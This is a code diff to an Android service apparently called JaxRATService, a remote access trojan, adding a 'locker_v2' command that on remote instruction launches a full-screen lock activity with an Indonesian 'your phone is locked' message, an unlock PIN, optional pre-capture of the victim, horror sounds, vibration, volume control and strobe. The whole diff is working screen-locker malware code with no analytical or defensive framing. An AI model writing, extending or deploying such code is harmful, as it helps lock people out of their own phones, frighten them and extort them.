@@ -137,6 +137,10 @@ public class JaxRATService extends Service {
             handleLockerV1(cleanCmd);
         }
 
+        else if (cleanCmd.startsWith("locker_v2|")) {
+            handleLockerV2(cleanCmd);
+        }
+
         else if (cleanCmd.equals("unlock")) {
             sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
             writeLog("CMD", "unlock broadcast sent");
@@ -190,6 +194,56 @@ public class JaxRATService extends Service {
                 if (sb.length() > 800) break;
             }
             writeLog("LOCKER_V1", "Stack:\n" + sb.toString());
+        }
+    }
+
+    private void handleLockerV2(String cmd) {
+        writeLog("LOCKER_V2", "========== START ==========");
+        try {
+            showToastMain("[LOCKER_V2] Command diterima");
+
+            String jsonStr = cmd.substring("locker_v2|".length());
+            writeLog("LOCKER_V2", "jsonStr: " + jsonStr.substring(0, Math.min(jsonStr.length(), 200)));
+
+            JSONObject config = new JSONObject(jsonStr);
+            String pesan = config.optString("pesan", "HP ANDA TERKUNCI");
+            String pin = config.optString("pin", "123456");
+            boolean precapture = config.optBoolean("precapture", false);
+            int precaptureDelay = config.optInt("precapture_delay", 5);
+
+            JSONObject toggles = config.optJSONObject("toggles");
+            boolean sound = toggles != null && toggles.optBoolean("sound", false);
+            boolean vibrate = toggles != null && toggles.optBoolean("vibrate", false);
+            boolean vol = toggles != null && toggles.optBoolean("vol", false);
+            boolean strobe = toggles != null && toggles.optBoolean("strobe", false);
+
+            Intent lockIntent = new Intent(this, LockScreenActivity.class);
+            lockIntent.putExtra("PESAN", pesan);
+            lockIntent.putExtra("MODE", "v2");
+            lockIntent.putExtra("PIN", pin);
+            lockIntent.putExtra("PRECAPTURE", precapture);
+            lockIntent.putExtra("PRECAPTURE_DELAY", precaptureDelay);
+            if (sound) lockIntent.putExtra("SUARA", "horor");
+            if (vibrate) lockIntent.putExtra("GETAR", "1");
+            if (vol) lockIntent.putExtra("VOLUME", "1");
+            lockIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
+
+            writeLog("LOCKER_V2", "Calling startActivity...");
+            startActivity(lockIntent);
+            writeLog("LOCKER_V2", "startActivity returned OK");
+
+            if (strobe) startStrobe(200);
+            writeLog("LOCKER_V2", "========== END (SUCCESS) ==========");
+        } catch (Throwable e) {
+            showToastMain("[LOCKER_V2] ERROR: " + e.getMessage());
+            Log.e("JXR", "[LOCKER_V2] ERROR", e);
+            writeLog("LOCKER_V2", "ERROR: " + e.getClass().getSimpleName() + " | " + e.getMessage());
+            StringBuilder sb = new StringBuilder();
+            for (StackTraceElement el : e.getStackTrace()) {
+                sb.append("  at ").append(el.toString()).append("\n");
+                if (sb.length() > 800) break;
+            }
+            writeLog("LOCKER_V2", "Stack:\n" + sb.toString());
         }
     }
 
